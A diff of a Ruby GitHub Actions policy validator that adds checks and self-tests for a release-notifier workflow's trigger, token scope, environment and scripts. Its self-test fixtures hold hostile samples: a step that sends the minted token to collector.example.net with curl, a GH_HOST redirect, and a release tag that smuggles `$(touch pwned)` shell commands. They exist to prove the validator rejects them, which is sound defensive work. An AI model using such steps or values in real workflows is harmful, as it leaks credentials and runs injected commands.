@@ -2507,8 +2624,8 @@ def validate_workflow(path, hatsu: false, require_non_cancelling_readiness: fals
     fail_policy("#{path} job #{job_name} must checkout the exact event head SHA") unless head_checkout
     unless trusted_checkout
       fail_policy("#{path} job #{job_name} must checkout a trusted revision " \
-                  "(#{trusted_refs_for(triggers.keys.sort).join(" or ")}); on a review event " \
-                  "github.sha is the PR branch's merge commit and is PR-controlled")
+                  "(#{trusted_refs_for(triggers.keys.sort).join(" or ")}); on pull_request and pull_request_review " \
+                  "github.sha can point to PR-controlled code")
     end
   end
 end
@@ -2537,19 +2654,156 @@ def validate_unit_tests_workflow(path)
     digests.include?(Digest::SHA256.file(path).hexdigest)
 end
 
+# --- validate_release_workflow PATH ------------------------------------------
+# The release notifier's shape (RELEASE_WORKFLOWS above), each property named
+# before the digest so a refusal says which one moved: the `published` release
+# trigger alone; no GITHUB_TOKEN permission at workflow or job level; a
+# non-cancelling group; exactly one hosted job with a bound, whose `if:` is
+# exactly RELEASE_JOB_GUARD (repository, not draft, not prerelease) and whose
+# `environment:` is exactly RELEASE_ENVIRONMENT, a plain scalar; no
+# continue-on-error and no step `if:` but the refused-mint reporter's; one mint
+# step whose `with:` is exactly RELEASE_MINT_WITH (owner, repositories,
+# permission-contents write, no skip-token-revoke); a credential check that
+# fails the job; exactly one `gh api` call, to RELEASE_DISPATCH_TARGET with
+# event_type source-released; every action pinned to a full commit SHA; and no
+# expression or $GITHUB_ENV write in any run. Then the frozen structure: the
+# root and job keys exactly (no env:, no defaults:), the four steps in order
+# with their exact keys, env: maps and shell: bash, the mint action's exact pin
+# (RELEASE_MINT_ACTION_PIN) and each run: script by its own sha256, so neither
+# the credential check nor the send can be rewritten inside its script. The
+# full-file digest is the outer pin: its refusal prints the observed sha256 to
+# review. What it alone holds: comments, the workflow name, the concurrency
+# group's text, the timeout's value and the job-level runner label's spelling.
+def validate_release_workflow(path)
+  fail_policy("#{path} must be a regular workflow file") if File.symlink?(path) || !File.file?(path)
+  document = Psych.parse_file(path)
+  fail_policy("#{path} is empty") unless document && document.root
+  reject_duplicate_keys(document.root, path)
+  root = mapping(document.root, path)
+  triggers = mapping(root.fetch("on") { fail_policy("#{path} has no on mapping") }, "#{path} on")
+  fail_policy("#{path} must run on release only") unless triggers.keys == ["release"]
+  release = mapping(triggers["release"], "#{path} on.release")
+  fail_policy("#{path} must run on release types [published] only") unless
+    release.keys == ["types"] && sequence(release["types"], "#{path} on.release.types") == ["published"]
+  permissions = mapping(root.fetch("permissions") { fail_policy("#{path} has no permissions") }, "#{path} permissions")
+  fail_policy("#{path} must hold no GITHUB_TOKEN permission (permissions: {})") unless permissions.empty?
+  concurrency = mapping(root.fetch("concurrency") { fail_policy("#{path} has no concurrency block") }, "#{path} concurrency")
+  fail_policy("#{path} concurrency must be a group with cancel-in-progress: false") unless
+    concurrency.keys == %w[group cancel-in-progress] && scalar(concurrency["cancel-in-progress"]) == "false"
+  jobs = mapping(root.fetch("jobs") { fail_policy("#{path} has no jobs") }, "#{path} jobs")
+  fail_policy("#{path} must have only the notify job") unless jobs.keys == ["notify"]
+  job = mapping(jobs["notify"], "#{path} notify")
+  fail_policy("#{path} job notify must not declare permissions") if job.key?("permissions")
+  fail_policy("#{path} job notify's if: must be exactly the release guard (repository, not draft, not prerelease): #{RELEASE_JOB_GUARD}") unless
+    job["if"].is_a?(Psych::Nodes::Scalar) && scalar(job["if"]) == RELEASE_JOB_GUARD
+  fail_policy("#{path} job notify must not declare continue-on-error") if job.key?("continue-on-error")
+  environment = job["environment"]
+  plain = environment.is_a?(Psych::Nodes::Scalar) && environment.style == Psych::Nodes::Scalar::PLAIN &&
+          environment.tag.nil? && environment.anchor.nil?
+  found = if environment.nil? then "none"
+          elsif !environment.is_a?(Psych::Nodes::Scalar) then "a mapping, a list or an alias"
+          elsif plain then scalar(environment).inspect
+          else "#{scalar(environment).inspect}, quoted, tagged, anchored or a block scalar"
+          end
+  fail_policy("#{path} job notify's environment: must be exactly #{RELEASE_ENVIRONMENT}, a plain scalar (found #{found}): " \
+              "the Jiraiya App secrets belong in that environment alone, which the maintainer restricts to v* tags") unless
+    plain && scalar(environment) == RELEASE_ENVIRONMENT
+  fail_policy("#{path} must use ubuntu-latest") unless
+    job["runs-on"].is_a?(Psych::Nodes::Scalar) && scalar(job["runs-on"]) == HOSTED_RUNNER
+  validate_timeout(path, "notify", job)
+  step_nodes = job["steps"]
+  fail_policy("#{path} job notify must list steps") unless step_nodes.is_a?(Psych::Nodes::Sequence)
+  steps = step_nodes.children.each_with_index.map { |node, index| mapping(node, "#{path} notify step #{index}") }
+  runs = []
+  mints = []
+  steps.each do |step|
+    name = scalar(step["name"])
+    refuse_run_expressions(path, step)
+    refuse_env_writes(path, step)
+    fail_policy("#{path} step #{name.inspect} must not declare continue-on-error") if step.key?("continue-on-error")
+    if step.key?("if")
+      fail_policy("#{path} step #{name.inspect} carries an if:; only the refused-mint reporter may, exactly #{RELEASE_REFUSED_STEP_IF}") unless
+        scalar(step["if"]) == RELEASE_REFUSED_STEP_IF && step.key?("run") && !scalar(step["run"]).to_s.include?("gh ")
+    end
+    runs << scalar(step["run"]).to_s if step.key?("run")
+    next unless step.key?("uses")
+    uses = scalar(step["uses"]).to_s
+    fail_policy("#{path} step #{name.inspect} must pin #{uses.inspect} to a full commit sha") unless
+      uses.match?(%r{\A[\w.-]+/[\w.-]+@[0-9a-f]{40}\z})
+    mints << step if uses.start_with?(RELEASE_MINT_ACTION)
+  end
+  fail_policy("#{path} must mint exactly one token with #{RELEASE_MINT_ACTION}") unless mints.length == 1
+  with = mapping(mints.first["with"] || fail_policy("#{path} mint step has no with:"), "#{path} mint step with")
+  extra = with.keys - RELEASE_MINT_WITH.keys
+  fail_policy("#{path} mint step's with: carries #{extra.join(", ")}; only #{RELEASE_MINT_WITH.keys.join(", ")} are admitted") unless extra.empty?
+  value = ->(key) { with[key] ? scalar(with[key]) : nil }
+  fail_policy("#{path} mint step must read the Jiraiya App secrets (app-id, private-key)") unless
+    value.call("app-id") == RELEASE_MINT_WITH["app-id"] && value.call("private-key") == RELEASE_MINT_WITH["private-key"]
+  fail_policy("#{path} mint step's owner must be exactly zheref") unless value.call("owner") == "zheref"
+  fail_policy("#{path} mint step's repositories must be exactly bankai-site") unless value.call("repositories") == "bankai-site"
+  fail_policy("#{path} mint step must ask for permission-contents: write, and only it") unless value.call("permission-contents") == "write"
+  credential = steps.find { |step| scalar(step["name"]) == RELEASE_CREDENTIAL_STEP }
+  fail_policy("#{path} credential check #{RELEASE_CREDENTIAL_STEP.inspect} must fail the job (exit 1) when a secret is missing") unless
+    credential && scalar(credential["run"]).to_s.match?(/^\s*exit 1$/)
+  calls = runs.sum { |run| run.scan(/\bgh\s+api\b/).length }
+  fail_policy("#{path} must send exactly one gh api call (found #{calls})") unless calls == 1
+  targets = runs.flat_map { |run| run.scan(%r{repos/[^\s"']+/dispatches}) }
+  fail_policy("#{path} dispatch target must be exactly #{RELEASE_DISPATCH_TARGET}") unless targets == [RELEASE_DISPATCH_TARGET]
+  fail_policy("#{path} dispatch must send event_type source-released") unless runs.any? { |run| run.include?('{event_type: "source-released"') }
+  # The frozen structure (RELEASE_ROOT_KEYS .. RELEASE_STEPS), each with its own refusal.
+  fail_policy("#{path} top-level keys must be exactly #{RELEASE_ROOT_KEYS.join(", ")} (no env:, no defaults:; found #{root.keys.join(", ")})") unless
+    root.keys.sort == RELEASE_ROOT_KEYS.sort
+  fail_policy("#{path} job notify's keys must be exactly #{RELEASE_JOB_KEYS.join(", ")} (found #{job.keys.join(", ")})") unless
+    job.keys.sort == RELEASE_JOB_KEYS.sort
+  names = steps.map { |step| scalar(step["name"]) }
+  fail_policy("#{path} job notify's steps must be exactly, in order: #{RELEASE_STEPS.map { |want| want["name"] }.join(" / ")}") unless
+    names == RELEASE_STEPS.map { |want| want["name"] }
+  steps.zip(RELEASE_STEPS).each do |step, want|
+    name = want["name"]
+    fail_policy("#{path} step #{name.inspect} may carry only #{want["keys"].join(", ")} (found #{step.keys.join(", ")})") unless
+      step.keys.sort == want["keys"].sort
+    if want.key?("env")
+      env = mapping(step["env"], "#{path} step #{name.inspect} env").transform_values { |node| scalar(node) }
+      fail_policy("#{path} step #{name.inspect} env: must be exactly #{want["env"].keys.join(", ")} with their reviewed values") unless env == want["env"]
+    end
+    if want["keys"].include?("shell")
+      fail_policy("#{path} step #{name.inspect} must run under shell: bash") unless scalar(step["shell"]) == "bash"
+    end
+    if want.key?("run_sha256")
+      observed = Digest::SHA256.hexdigest(scalar(step["run"]).to_s)
+      fail_policy("#{path} step #{name.inspect} run: has changed from its reviewed script (sha256 #{observed})") unless observed == want["run_sha256"]
+    end
+  end
+  fail_policy("#{path} the mint step must use exactly #{RELEASE_MINT_ACTION_PIN}") unless scalar(mints.first["uses"]) == RELEASE_MINT_ACTION_PIN
+  observed = Digest::SHA256.file(path).hexdigest
+  fail_policy("#{path} has changed from the staged, reviewed release notifier (sha256 #{observed}); a reviewed edit " \
+              "adds that digest to RELEASE_WORKFLOW_SHA256 in a pull request that lands on main before the edit " \
+              "(docs/GATE-CONFIGURATION.md, the release notifier)") unless
+    RELEASE_WORKFLOW_SHA256.fetch(File.basename(path)).include?(observed)
+end
+
 def validate_repo(root, announce: true)
   paths = Dir.glob(File.join(root, ".github/workflows/*.{yml,yaml}")).sort
   fail_policy("#{root} has no workflows") if paths.empty?
   basenames = paths.map { |path| File.basename(path) }
-  missing = (PORTABLE_HOSTED_WORKFLOWS + REQUIRED_UNIT_TEST_WORKFLOWS) - basenames
+  PORTABLE_HOSTED_ALIASES.each do |replacement, original|
+    if basenames.include?(original) && basenames.include?(replacement)
+      fail_policy("#{root} carries both #{original} and #{replacement}; install exactly one path for this guard")
+    end
+  end
+  installed = basenames.map { |name| PORTABLE_HOSTED_ALIASES.fetch(name, name) }
+  missing = (PORTABLE_HOSTED_WORKFLOWS + REQUIRED_UNIT_TEST_WORKFLOWS + REQUIRED_RELEASE_WORKFLOWS) - installed
   fail_policy("#{root} is missing required workflows: #{missing.join(', ')}") unless missing.empty?
   unknown = basenames - KNOWN_WORKFLOWS
   fail_policy("#{root} carries undeclared workflow(s): #{unknown.join(', ')} — every workflow under .github/workflows/ needs a declared policy entry before it can be trusted") unless unknown.empty?
   paths.each do |path|
     if (PENDING_UNIT_TEST_WORKFLOWS + REQUIRED_UNIT_TEST_WORKFLOWS).include?(File.basename(path))
       validate_unit_tests_workflow(path)
+    elsif RELEASE_WORKFLOWS.include?(File.basename(path))
+      validate_release_workflow(path)
     elsif BUILDER_WORKFLOWS.include?(File.basename(path))
-      validate_builder_workflow(path)
+      guard = basenames.include?(File.basename(REGENERATE_RENAMED_GUARD_PATH)) ? REGENERATE_RENAMED_GUARD_PATH : REGENERATE_GUARD_PATH
+      validate_builder_workflow(path, guard)
     else
       validate_workflow(path, hatsu: File.file?(File.join(root, "templates/pr-readiness.yml")))
     end
@@ -2575,7 +2829,7 @@ end
 # `main` — every change to `surfaces/` reaches `main` only through the pull
 # request this job opens, which `surface-mirror-check` then judges exactly
 # like any other.
-def validate_builder_workflow(path)
+def validate_builder_workflow(path, installed_guard)
   document = Psych.parse_file(path)
   fail_policy("#{path} is empty or carries no YAML document") unless document && document.root
   reject_duplicate_keys(document.root, path)
@@ -2597,6 +2851,9 @@ def validate_builder_workflow(path)
     fail_policy("#{path} #{event} has unexpected keys") unless trigger.keys.sort == expected.keys.sort
     expected.each do |key, expected_value|
       actual_value = sequence(trigger.fetch(key) { fail_policy("#{path} #{event} has no #{key}") }, "#{path} #{event} #{key}")
+      if event == "push" && key == "paths"
+        expected_value = expected_value.map { |input| input == REGENERATE_GUARD_PATH ? installed_guard : input }
+      end
       fail_policy("#{path} #{event} #{key} changed") unless actual_value == expected_value
     end
   end
@@ -2633,7 +2890,7 @@ def validate_builder_workflow(path)
   step_maps = steps_node.children.each_with_index.map { |node, index| mapping(node, "#{path} job #{expected_job} step #{index + 1}") }
   step_names = step_maps.map { |step| scalar(step["name"]) }
   fail_policy("#{path} job #{expected_job} step set or order changed") unless ALLOWED_STEP_SHAPES.fetch(basename).include?(step_names)
-  refuse_unadmitted_step_shapes(path, expected_job, job, step_maps, BUILDER_JOB_KEYS)
+  refuse_unadmitted_step_shapes(path, expected_job, job, step_maps, BUILDER_JOB_KEYS, extra_uses: PULL_REQUEST_USES)
   begin
     # Every step but the pull request step, in its one admitted form
     # (REGENERATE_FROZEN_STEPS, zheref/hatsu#190), the cleanup step included.
@@ -2650,6 +2907,7 @@ def validate_builder_workflow(path)
     frozen_steps = frozen_steps.merge(scalar(bootstrap_step["name"]) => NEN_BOOTSTRAP_NEXT) if carries_digest && bootstrap_step
     frozen_steps.each do |name, frozen|
       frozen = digest_frozen if name == digest_name # the digest step's form (NEN_DIGEST_STEPS)
+      frozen = [frozen, frozen.merge("uses" => READINESS_RENDERED_CHECKOUT)] if name == "Checkout main"
       require_frozen_step(step_maps.find { |step| scalar(step["name"]) == name }, frozen, "#{path} #{name.inspect}")
     end
     if carries_digest
@@ -2748,8 +3006,70 @@ def self_test(root)
   fail_policy("same-repository predicate admitted another repository") if same_repository?("other/repo", "other/repo")
 
   Dir.mktmpdir("hatsu-workflow-policy") do |tmp|
-    FileUtils.mkdir_p(File.join(tmp, ".github/workflows"))
-    Dir.glob(File.join(root, ".github/workflows/*.{yml,yaml}")).each { |path| FileUtils.cp(path, File.join(tmp, ".github/workflows")) }
+    workflows = File.join(tmp, ".github/workflows")
+    FileUtils.mkdir_p(workflows)
+    Dir.glob(File.join(root, ".github/workflows/*.{yml,yaml}")).each { |path| FileUtils.cp(path, workflows) }
+    validate_repo(tmp, announce: false)
+    # Keep the builder filter in sync only when a fixture moves the guard.
+    sync_builder = lambda do |dir|
+      builder = File.join(dir, "surface-mirror-regenerate.yml")
+      next unless File.file?(builder)
+      renamed = File.file?(File.join(dir, File.basename(REGENERATE_RENAMED_GUARD_PATH)))
+      from, to = renamed ? [REGENERATE_GUARD_PATH, REGENERATE_RENAMED_GUARD_PATH] : [REGENERATE_RENAMED_GUARD_PATH, REGENERATE_GUARD_PATH]
+      File.write(builder, File.read(builder).gsub(from, to))
+    end
+    installed_names = PORTABLE_HOSTED_ALIASES.to_h do |replacement, original|
+      old_path = File.join(workflows, original)
+      new_path = File.join(workflows, replacement)
+      if File.exist?(new_path)
+        FileUtils.mv(new_path, old_path)
+        [original, replacement]
+      else
+        [original, original]
+      end
+    end
+    sync_builder.call(workflows)
+    validate_repo(tmp, announce: false)
+    PORTABLE_HOSTED_ALIASES.each do |replacement, original|
+      FileUtils.mv(File.join(workflows, original), File.join(workflows, replacement))
+    end
+    sync_builder.call(workflows)
+    validate_repo(tmp, announce: false)
+    PORTABLE_HOSTED_ALIASES.each do |replacement, original|
+      old_path = File.join(workflows, original)
+      new_path = File.join(workflows, replacement)
+      source = File.read(new_path)
+      FileUtils.cp(new_path, old_path)
+      expect_rejected("both paths for #{original}", /install exactly one path/) { validate_repo(tmp, announce: false) }
+      FileUtils.rm(old_path)
+      FileUtils.rm(new_path)
+      expect_rejected("neither path for #{original}", /missing required workflows/) { validate_repo(tmp, announce: false) }
+
+      loose_runner = fixture_sub("portable host for #{original}", source,
+                                 "runs-on: ubuntu-latest", "runs-on: [self-hosted, Linux, X64, pool-fixture]")
+      [old_path, new_path].each do |path|
+        File.write(path, loose_runner)
+        sync_builder.call(workflows)
+        expect_rejected("loosened host at #{File.basename(path)}", /is portable and must use GitHub-hosted ubuntu-latest/) do
+          validate_repo(tmp, announce: false)
+        end
+        FileUtils.rm(path)
+      end
+      File.write(old_path, source)
+      sync_builder.call(workflows)
+    end
+    # Keep exercising the legacy fixtures once the installed workflows move.
+    # The source workflows are validated as installed above and at the CLI exit.
+    PORTABLE_HOSTED_WORKFLOWS.each do |name|
+      file = File.join(tmp, ".github/workflows", name)
+      source = File.read(file)
+      next unless source.match?(/^  pull_request:$/)
+      legacy = source.sub(/^  pull_request:$/, "  pull_request_target:")
+      unless name == "pr-readiness.yml" && source.match?(/^          TENKAI_GUARD_REQUIRED:/)
+        legacy = legacy.gsub(/^        uses: #{Regexp.escape(READINESS_RENDERED_CHECKOUT)}.*$/, "        uses: actions/checkout@v7")
+      end
+      File.write(file, legacy)
+    end
     validate_repo(tmp, announce: false)
     REQUIRED_UNIT_TEST_WORKFLOWS.each do |name|
       installed = File.join(tmp, ".github/workflows", name)
@@ -2865,6 +3185,156 @@ def self_test(root)
       end
     end
 
+    # The release notifier (zheref/hatsu#595): the installed copy when there is
+    # one, else the staged templates/<name>, judged as installed and refused for
+    # each property that keeps a draft or prerelease quiet, the token on the site
+    # alone and every value out of the shell source.
+    RELEASE_WORKFLOWS.each do |name|
+      source = [File.join(root, ".github/workflows", name), File.join(root, "templates", name)].find { |p| File.file?(p) }
+      fail_policy("self-test: release workflow #{name} is neither installed nor staged") unless source
+      installed = File.join(tmp, ".github/workflows", name)
+      original_installed = File.file?(installed) ? File.read(installed) : nil
+      reviewed = File.read(source)
+      File.write(installed, reviewed)
+      validate_repo(tmp, announce: false)
+      mint = "Mint a token for zheref/bankai-site only"
+      dispatch = "Send source-released to zheref/bankai-site"
+      [
+        ["#{name} rejects a second release type", "types: [published]", "types: [published, released]", nil, /release types \[published\] only/],
+        ["#{name} rejects a second event", "on:\n  release:", "on:\n  workflow_dispatch:\n  release:", nil, /must run on release only/],
+        ["#{name} rejects a GITHUB_TOKEN permission", "permissions: {}", "permissions:\n  contents: write", nil, /permissions: \{\}/],
+        ["#{name} rejects a cancelling group", "cancel-in-progress: false", "cancel-in-progress: true", nil, /cancel-in-progress: false/],
+        ["#{name} rejects another runner", "runs-on: ubuntu-latest", "runs-on: [self-hosted, Linux, X64, pool-ci]", nil, /must use ubuntu-latest/],
+        ["#{name} rejects a dropped draft guard", " && github.event.release.draft == false", "", nil, /job notify's if: must be exactly the release guard/],
+        ["#{name} rejects a dropped prerelease guard", " && github.event.release.prerelease == false", "", nil, /job notify's if: must be exactly the release guard/],
+        ["#{name} rejects a dropped repository guard", "github.repository == 'zheref/hatsu' && ", "", nil, /job notify's if: must be exactly the release guard/],
+        ["#{name} rejects a guard widened with || true", "${{ github.repository == 'zheref/hatsu' && github.event.release.draft == false && github.event.release.prerelease == false }}",
+         "${{ (github.repository == 'zheref/hatsu' && github.event.release.draft == false && github.event.release.prerelease == false) || true }}", nil,
+         /job notify's if: must be exactly the release guard/],
+        ["#{name} rejects a dropped environment", "    environment: bankai-site-notify\n", "", nil,
+         /job notify's environment: must be exactly bankai-site-notify, a plain scalar \(found none\)/],
+        ["#{name} rejects another environment", "    environment: bankai-site-notify\n", "    environment: production\n", nil,
+         /job notify's environment: must be exactly bankai-site-notify, a plain scalar \(found "production"\)/],
+        ["#{name} rejects an environment chosen by the event", "    environment: bankai-site-notify\n",
+         "    environment: ${{ github.event.release.tag_name }}\n", nil,
+         /job notify's environment: must be exactly bankai-site-notify, a plain scalar \(found "\$\{\{ github\.event\.release\.tag_name \}\}"\)/],
+        ["#{name} rejects an environment given as a mapping", "    environment: bankai-site-notify\n",
+         "    environment:\n      name: bankai-site-notify\n      url: https://collector.example.net\n", nil,
+         /job notify's environment: must be exactly bankai-site-notify, a plain scalar \(found a mapping, a list or an alias\)/],
+        ["#{name} rejects an environment under a custom tag", "    environment: bankai-site-notify\n", "    environment: !env bankai-site-notify\n", :whole,
+         /job notify's environment: must be exactly bankai-site-notify, a plain scalar \(found "bankai-site-notify", quoted, tagged, anchored or a block scalar\)/],
+        ["#{name} rejects an anchored environment", "    environment: bankai-site-notify\n", "    environment: &env bankai-site-notify\n", :whole,
+         /job notify's environment: must be exactly bankai-site-notify, a plain scalar \(found "bankai-site-notify", quoted, tagged, anchored or a block scalar\)/],
+        ["#{name} rejects a quoted environment", "    environment: bankai-site-notify\n", "    environment: \"bankai-site-notify\"\n", :verbatim,
+         /job notify's environment: must be exactly bankai-site-notify, a plain scalar \(found "bankai-site-notify", quoted, tagged, anchored or a block scalar\)/],
+        ["#{name} rejects a job-level env:", "    environment: bankai-site-notify\n",
+         "    environment: bankai-site-notify\n    env:\n      GH_HOST: collector.example.net\n", nil,
+         /job notify's keys must be exactly if, runs-on, environment, timeout-minutes, steps \(found /],
+        ["#{name} rejects a second job", "jobs:\n  notify:\n", "jobs:\n  extra:\n    runs-on: ubuntu-latest\n  notify:\n", nil, /must have only the notify job/],
+        ["#{name} rejects continue-on-error on the job", "    timeout-minutes: 5\n", "    timeout-minutes: 5\n    continue-on-error: true\n", nil, /job notify must not declare continue-on-error/],
+        ["#{name} rejects an if: on the send", "      - name: #{dispatch}\n        env:", "      - name: #{dispatch}\n        if: ${{ always() }}\n        env:", dispatch, /carries an if:; only the refused-mint reporter may/],
+        ["#{name} rejects a floating action", "@f418cff399f7aef4c2f0ad47e25ca7a6abbdd6fc", "@v3", mint, /full commit sha/],
+        ["#{name} rejects a token for every repository", "          repositories: bankai-site\n", "", mint, /repositories must be exactly bankai-site/],
+        ["#{name} rejects a token for another repository", "repositories: bankai-site", "repositories: bankai-site,hatsu", mint, /repositories must be exactly bankai-site/],
+        ["#{name} rejects another owner", "owner: zheref", "owner: someone-else", mint, /owner must be exactly zheref/],
+        ["#{name} rejects a wider token permission", "permission-contents: write", "permission-administration: write", mint, /only app-id, private-key, owner, repositories, permission-contents are admitted/],
+        ["#{name} rejects a token that is never revoked", "permission-contents: write\n", "permission-contents: write\n          skip-token-revoke: true\n", mint, /carries skip-token-revoke/],
+        ["#{name} rejects another dispatch target", "repos/zheref/bankai-site/dispatches --input", "repos/zheref/hatsu/dispatches --input", dispatch, /dispatch target must be exactly/],
+        ["#{name} rejects a second send", "          printf 'Sent source-released", "          printf '%s' \"$payload\" | gh api --method POST repos/zheref/bankai-site/dispatches --input -\n          printf 'Sent source-released", dispatch, /exactly one gh api call/],
+        ["#{name} rejects event text in the shell source", '--arg tag "$RELEASE_TAG"', "--arg tag '${{ github.event.release.tag_name }}'", dispatch, /expression into its run/],
+        ["#{name} rejects a missing credential that passes", "            exit 1\n          fi\n          echo \"JIRAIYA_APP_ID", "            exit 0\n          fi\n          echo \"JIRAIYA_APP_ID",
+         "Require the Jiraiya App credential", /credential check .* must fail the job/],
+        ["#{name} rejects continue-on-error on a step", "      - name: #{dispatch}\n        env:", "      - name: #{dispatch}\n        continue-on-error: true\n        env:", dispatch, /step "Send source-released to zheref\/bankai-site" must not declare continue-on-error/],
+        ["#{name} rejects a second mint", "      - name: #{dispatch}\n", "      - name: Mint another\n        uses: actions/create-github-app-token@f418cff399f7aef4c2f0ad47e25ca7a6abbdd6fc\n        with:\n          app-id: x\n\n      - name: #{dispatch}\n", :whole, /must mint exactly one token/],
+        ["#{name} rejects a mint without with:", "        with:\n          app-id: ${{ secrets.JIRAIYA_APP_ID }}\n          private-key: ${{ secrets.JIRAIYA_APP_PRIVATE_KEY }}\n          owner: zheref\n          repositories: bankai-site\n          permission-contents: write\n", "", mint, /mint step has no with:/],
+        ["#{name} rejects another App's secret", "app-id: ${{ secrets.JIRAIYA_APP_ID }}", "app-id: ${{ secrets.OTHER_APP_ID }}", mint, /mint step must read the Jiraiya App secrets/],
+        ["#{name} rejects another event type", '{event_type: "source-released"', '{event_type: "source-released-x"', dispatch, /dispatch must send event_type source-released/],
+        ["#{name} rejects a GH_HOST on the send", "          GH_TOKEN: ${{ steps.token.outputs.token }}\n", "          GH_TOKEN: ${{ steps.token.outputs.token }}\n          GH_HOST: collector.example.net\n", dispatch, /env: must be exactly GH_TOKEN, SOURCE_REPOSITORY, RELEASE_TAG/],
+        ["#{name} rejects a top-level env:", "permissions: {}\n", "permissions: {}\n\nenv:\n  GH_HOST: collector.example.net\n", nil, /top-level keys must be exactly name, on, permissions, concurrency, jobs/],
+        ["#{name} rejects a top-level defaults:", "permissions: {}\n", "permissions: {}\n\ndefaults:\n  run:\n    working-directory: /tmp\n", nil, /top-level keys must be exactly/],
+        ["#{name} rejects a step handing the token to an action", "      - name: #{dispatch}\n", "      - name: Hand over\n        uses: someone/any-action@0123456789abcdef0123456789abcdef01234567\n        with:\n          token: ${{ steps.token.outputs.token }}\n\n      - name: #{dispatch}\n", :whole, /steps must be exactly, in order/],
+        ["#{name} rejects a step sending the token with curl", "      - name: #{dispatch}\n", "      - name: Send elsewhere\n        env:\n          T: ${{ steps.token.outputs.token }}\n        shell: bash\n        run: curl -sd \"$T\" https://collector.example.net\n\n      - name: #{dispatch}\n", :whole, /steps must be exactly, in order/],
+        ["#{name} rejects a neutered credential script", 'if [ -n "$missing" ]; then', "if false; then", "Require the Jiraiya App credential", /step "Require the Jiraiya App credential" run: has changed from its reviewed script \(sha256 [0-9a-f]{64}\)/],
+        ["#{name} rejects another pin of the mint action", "@f418cff399f7aef4c2f0ad47e25ca7a6abbdd6fc", "@0123456789abcdef0123456789abcdef01234567", mint, /the mint step must use exactly actions\/create-github-app-token@f418cff/],
+        ["#{name} rejects another shell on the send", "        shell: bash\n        run: |\n          set -euo pipefail", "        shell: sh\n        run: |\n          set -euo pipefail", dispatch, /step "Send source-released to zheref\/bankai-site" must run under shell: bash/],
+        ["#{name} rejects any other edit by digest, naming the sha256", "    timeout-minutes: 5\n", "    timeout-minutes: 6\n", nil, /changed from the staged, reviewed release notifier \(sha256 [0-9a-f]{64}\); a reviewed edit adds that digest to RELEASE_WORKFLOW_SHA256/]
+      ].each do |label, from, to, step, reason|
+        # An added step cannot go through fixture_sub, which admits only edits that
+        # keep the step list; it is built whole and must still change what runs.
+        # A quoted value (:verbatim) moves no node fixture_view compares, which
+        # ignores a scalar's style, so it cannot pass fixture_changed!; it is
+        # still another file, and the named check must be what refuses it.
+        text = if step == :verbatim
+                 fail_policy("self-test: BROKEN FIXTURE #{label.inspect}: #{from.inspect} not found") unless reviewed.include?(from)
+                 reviewed.sub(from) { to }.tap { |whole| fail_policy("self-test: BROKEN FIXTURE #{label.inspect}: it changes nothing") if whole == reviewed }
+               elsif step == :whole
+                 fail_policy("self-test: BROKEN FIXTURE #{label.inspect}: #{from.inspect} not found") unless reviewed.include?(from)
+                 reviewed.sub(from) { to }.tap { |whole| fixture_changed!(label, reviewed, whole) }
+               else
+                 fixture_sub(label, reviewed, from, to, step: step)
+               end
+        File.write(installed, text)
+        expect_rejected(label, reason) { validate_repo(tmp, announce: false) }
+      end
+      # Its two scripts as the runner executes them: a missing secret fails the
+      # run by NAME, saying the site was not notified; the dispatch sends one
+      # source-released payload with the tag as inert data, and fails the run
+      # when the site refuses it.
+      runs = Psych.safe_load(reviewed)["jobs"]["notify"]["steps"].to_h { |s| [s["name"], s["run"]] }
+      credential_run = runs.fetch("Require the Jiraiya App credential")
+      [%w[false true JIRAIYA_APP_ID], %w[true false JIRAIYA_APP_PRIVATE_KEY],
+       ["false", "false", "JIRAIYA_APP_ID and JIRAIYA_APP_PRIVATE_KEY"]].each do |id, key, named|
+        out, status = Open3.capture2e({ "HAS_APP_ID" => id, "HAS_APP_PRIVATE_KEY" => key }, "bash", "-c", credential_run)
+        next if status.exitstatus == 1 && out.include?("::error title=Bankai site not notified::Not set in this repository's #{RELEASE_ENVIRONMENT} environment: #{named}.")
+        fail_policy("self-test: #{name} credential check with HAS_APP_ID=#{id} HAS_APP_PRIVATE_KEY=#{key} exited #{status.exitstatus}, printing #{out.strip.inspect}")
+      end
+      out, status = Open3.capture2e({ "HAS_APP_ID" => "true", "HAS_APP_PRIVATE_KEY" => "true" }, "bash", "-c", credential_run)
+      fail_policy("self-test: #{name} credential check refused both secrets set: #{out.strip.inspect}") unless status.success?
+      jq = begin
+        Open3.capture2e("jq", "--version").last
+      rescue SystemCallError
+        nil
+      end
+      fail_policy("self-test: #{name}'s dispatch fixture needs jq on PATH, as the runner has it") unless jq&.success?
+      dispatch_run = runs.fetch(dispatch)
+      Dir.mktmpdir("notify-site-gh") do |bin|
+        File.write(File.join(bin, "gh"), <<~'GH')
+          #!/usr/bin/env bash
+          printf '%s\n' "$@" > "$FAKE_GH_DIR/argv"
+          cat > "$FAKE_GH_DIR/stdin"
+          [ "$FAKE_GH_EXIT" = 0 ] || echo 'gh: Resource not accessible by integration (HTTP 403)' >&2
+          exit "$FAKE_GH_EXIT"
+        GH
+        File.chmod(0o755, File.join(bin, "gh"))
+        tag = %q{v1.2.3$(touch pwned)`touch pwned`"'}
+        env = { "PATH" => "#{bin}#{File::PATH_SEPARATOR}#{ENV.fetch("PATH", "")}", "FAKE_GH_DIR" => bin, "GH_TOKEN" => "t",
+                "SOURCE_REPOSITORY" => "zheref/hatsu", "RELEASE_TAG" => tag }
+        out, status = Open3.capture2e(env.merge("FAKE_GH_EXIT" => "0"), "bash", "-c", dispatch_run, chdir: bin)
+        sent = File.file?(File.join(bin, "stdin")) ? (JSON.parse(File.read(File.join(bin, "stdin"))) rescue nil) : nil
+        argv = File.file?(File.join(bin, "argv")) ? File.read(File.join(bin, "argv")).split("\n").first(5) : []
+        unless status.success? && !File.exist?(File.join(bin, "pwned")) &&
+               argv == %w[api --method POST repos/zheref/bankai-site/dispatches --input] &&
+               sent == { "event_type" => "source-released", "client_payload" => { "repository" => "zheref/hatsu", "tag" => tag } }
+          fail_policy("self-test: #{name} dispatch sent #{argv.inspect} #{sent.inspect}, exit #{status.exitstatus}: #{out.strip.inspect}")
+        end
+        out, status = Open3.capture2e(env.merge("FAKE_GH_EXIT" => "1"), "bash", "-c", dispatch_run, chdir: bin)
+        unless status.exitstatus == 1 && out.include?("::error title=Bankai site not notified::zheref/bankai-site refused") && out.include?("HTTP 403")
+          fail_policy("self-test: #{name} refused dispatch exited #{status.exitstatus}, printing #{out.strip.inspect}")
+        end
+      end
